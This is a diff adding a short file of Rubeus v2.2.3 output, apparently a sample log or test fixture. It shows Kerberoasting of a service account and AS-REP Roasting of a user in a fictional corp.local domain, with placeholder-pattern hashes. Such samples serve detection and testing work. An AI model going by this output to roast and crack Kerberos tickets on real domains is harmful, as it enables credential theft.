@@ -1,0 +1,16 @@
+   ______        _
+  (_____ \      | |
+   _____) )_   _| |__  _____ _   _  ___
+  |  __  /| | | |  _ \| ___ | | | |/___)
+  | |  \ \| |_| | |_) ) ____| |_| |___ |
+  |_|   |_|____|____/|_____)____/(___/
+
+  v2.2.3
+
+[*] Action: Kerberoasting
+[*] SamAccountName         : svc_sql
+[*] SPN                    : MSSQLSvc/dc01.corp.local:1433
+[*] Hash                   : $krb5tgs$23$*svc_sql$CORP.LOCAL$MSSQLSvc/dc01.corp.local:1433*$AABBCCDD$11223344556677889900AABBCCDDEEFF11223344556677889900AABBCCDDEEFF
+[*] Action: AS-REP Roasting
+[*] User                   : jdoe
+[*] Hash                   : $krb5asrep$23$jdoe@CORP.LOCAL:1122334455667788990011223344556677889900112233445566778899001122$AABBCCDDEEFF00112233445566778899
